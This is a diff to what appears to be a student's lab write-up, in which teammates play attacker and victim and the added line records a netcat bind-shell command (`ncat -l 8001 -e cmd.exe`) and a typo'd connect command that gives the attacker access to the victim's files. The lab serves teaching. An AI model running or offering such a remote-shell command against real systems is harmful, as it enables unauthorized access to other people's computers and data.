@@ -5,7 +5,7 @@
 # What were the commands used?
 - We start off this assignment by downloading nmap allowing our systems to ping each other 
 
-- After this my teammate became Eve (attack) and I became Alice (victim)
+- After this my teammate became Eve (attack) and I became Alice (victim). In the picture below I run the command `ncat -l 8001 -e cmd.exe -v` which switches my port to 8001. Then Eve runs the command `nact 10.0.16.138 8001` which allows access to my computer and all my files. 
 ![image](https://user-images.githubusercontent.com/113852568/193847675-30e0cc34-471b-477c-9fd7-c7c12e41e96c.png)
 
 ***
